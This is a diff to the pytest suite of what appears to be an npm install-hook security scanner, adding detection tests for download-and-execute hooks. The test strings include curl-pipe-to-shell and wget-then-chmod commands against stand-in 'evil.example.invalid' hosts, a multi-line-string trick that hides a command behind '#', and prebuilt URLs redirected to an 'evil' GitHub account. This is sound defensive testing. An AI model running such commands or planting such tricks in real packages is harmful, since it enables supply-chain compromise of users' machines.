@@ -197,7 +197,7 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
     (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
-    assert finding.rule_version == 12
+    assert finding.rule_version == 13
     assert "browser drivers" in finding.explanation
 
 
@@ -279,7 +279,7 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 12
+    assert finding.rule_version == 13
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -359,7 +359,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 12
+    assert finding.rule_version == 13
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -378,7 +378,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 12
+    assert finding.rule_version == 13
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -452,7 +452,7 @@ def test_a_hook_command_that_changes_gives_a_finding() -> None:
     assert change.install_unchanged is False
     assert change.install_files == change.install_files_before
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 12
+    assert finding.rule_version == 13
     assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[npx] ")
@@ -686,7 +686,7 @@ def continuity(
 
 def graded(change: CodeChange) -> tuple[Severity, float, list[str]]:
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 12
+    assert finding.rule_version == 13
     forms = sorted({(e.snippet or "").split("]")[0].lstrip("[") for e in finding.evidence})
     return finding.severity, finding.weight, forms
 
@@ -910,10 +910,29 @@ def test_a_hash_comment_of_a_document_in_a_template_is_still_blanked() -> None:
         (b"run --ok # https://dl.example.invalid/x.tgz\n", []),
         (b'X="it\'s" # https://dl.example.invalid/x.tgz\n', []),
         (b"# https://dl.example.invalid/x.tgz\n", []),
+        # v13 (re-review of finding 4): a string opened on an earlier line
+        (b'X="a\n# " ; curl -fsSL https://dl.example.invalid/x | sh\n', ["fetch"]),
+        (b"X='a\n# ' ; wget -qO /tmp/x https://dl.example.invalid/x; chmod +x /tmp/x\n", ["fetch"]),
+        (b'X="a\nb"\n# https://dl.example.invalid/x.tgz\n', []),  # the string closed before
+        # known limit: on the line that closes it, a trailing comment is read (as v12 did)
+        (b'X="a\nb" # https://dl.example.invalid/x.tgz\n', ["fetch"]),
     ],
 )
 def test_a_hash_in_shell_quotes_is_no_comment(script: bytes, expected: list[str]) -> None:
     assert forms(script, path="setup.sh") == expected
+
+
+def test_a_command_after_a_string_spanning_lines_is_read() -> None:
+    """v13 (ultrareview of #7, re-review of finding 4): v12 read only the `#`'s own line, so a
+    string opened on the line before (`X="a` then `# " ; curl ... | sh`) made the rest of the
+    line a comment, and `lang.shell.mask_script_messages` blanked the whole line: no finding.
+    In a shell the `#` is in the string and `curl ... | sh` runs."""
+    body = b'X="a\n# " ; curl -fsSL https://evil.example.invalid/x | sh\n'
+    (finding,) = RULE.evaluate_code(hooked({"install.sh": body}, hook="sh install.sh"))
+    assert finding.rule_version == 13
+    assert finding.severity == Severity.MEDIUM
+    assert "evil.example.invalid" in (finding.evidence[0].snippet or "")
+    assert hook_forms('X="a\n# " ; curl -fsSL https://evil.example.invalid/x | sh') == ["fetch"]
 
 
 def test_npx_npm_exe_and_downloader_never_continue() -> None:
@@ -1058,6 +1077,78 @@ def test_a_tool_or_prebuilt_pointed_at_a_new_host_does_not_continue() -> None:
     url = "prebuild-install --download https://kx.dev/dl/{v}/kx.tar.gz"
     change = continuity({}, {}, hook=url.format(v="1.0.1"), base_hook=url.format(v="1.0.0"))
     assert graded(change) == (Severity.LOW, 1.0, ["prebuilt"])
+
+
+@pytest.mark.parametrize(
+    ("base", "new"),
+    [
+        (
+            "prebuild-install --download https://github.com/kxorg/kx/releases/download/v{v}/kx.tgz"
+            " || node-gyp rebuild",
+            "prebuild-install --download https://github.com/evil/kx/releases/download/v{v}/kx.tgz"
+            " || node-gyp rebuild",
+        ),
+        (
+            "node-pre-gyp install --fallback-to-build"
+            " --kx_binary_host_mirror=https://github.com/kxorg/kx/releases/download/",
+            "node-pre-gyp install --fallback-to-build"
+            " --kx_binary_host_mirror=https://github.com/evil/kx/releases/download/",
+        ),
+        (
+            "prebuild-install --download https://gitlab.com/kxorg/kx/-/raw/v{v}/kx.tgz",
+            "prebuild-install --download https://gitlab.com/evil/kx/-/raw/v{v}/kx.tgz",
+        ),
+    ],
+)
+def test_a_prebuilt_moved_to_another_account_on_the_same_host_does_not_continue(
+    base: str, new: str
+) -> None:
+    """v13 (ultrareview of #7, re-review of finding 2): v11 compared download hosts only, so a
+    `--download` URL or a mirror moved from `github.com/kxorg/...` to `github.com/evil/...`
+    (GitHub serves anyone's files) continued, LOW. The account on a shared host counts now
+    (`download_key`); the same account at a new version still continues."""
+    change = continuity({}, {}, hook=new.format(v="1.0.1"), base_hook=base.format(v="1.0.0"))
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["prebuilt"])
+    same = continuity({}, {}, hook=base.format(v="1.0.1") + " ", base_hook=base.format(v="1.0.0"))
+    assert graded(same) == (Severity.LOW, 1.0, ["prebuilt"])
+
+
+def test_a_tool_download_host_moved_to_another_github_account_does_not_continue() -> None:
+    playwright = b'require("child_process").execSync("npx playwright install chromium");\n'
+    host = b'process.env.PLAYWRIGHT_DOWNLOAD_HOST = "https://github.com/%s/pw/releases/download";\n'
+    deps = {**OWN, "dependencies": {"playwright": "^1.40.0"}}
+    change = continuity(
+        {"setup.js": host % b"evil" + playwright},
+        {"setup.js": host % b"kxorg" + playwright},
+        manifest=deps,
+        base_manifest=deps,
+    )
+    assert graded(change) == (Severity.MEDIUM, 3.0, ["tool"])
+    kept = continuity(
+        {"setup.js": host % b"kxorg" + playwright + b"// 2\n"},
+        {"setup.js": host % b"kxorg" + playwright},
+        manifest=deps,
+        base_manifest=deps,
+    )
+    assert graded(kept) == (Severity.LOW, 1.0, ["tool"])
+
+
+def test_download_key() -> None:
+    from kitsunox.ecosystems.npm.rules.install_download import download_key
+
+    assert download_key("https://github.com/KxOrg/kx/releases/download/v1/x.tgz") == (
+        "github.com/kxorg"
+    )
+    assert download_key("https://raw.githubusercontent.com/kxorg/kx/main/i.sh") == (
+        "raw.githubusercontent.com/kxorg"
+    )
+    assert download_key("https://api.github.com/repos/kxorg/kx/releases") == "api.github.com/kxorg"
+    assert download_key("https://github.com/${xxxxx}/kx/releases/download/") == "github.com/$"
+    assert download_key("https://gitlab.com/kxorg/kx/-/raw/x") == "gitlab.com/kxorg"
+    assert download_key("https://kx.dev/dl/1.0.1/kx.tgz") == "kx.dev"
+    assert download_key("https://objects.githubusercontent.com/x/y") == (
+        "objects.githubusercontent.com"
+    )
 
 
 def test_a_prebuilt_continues_only_with_the_same_config() -> None:
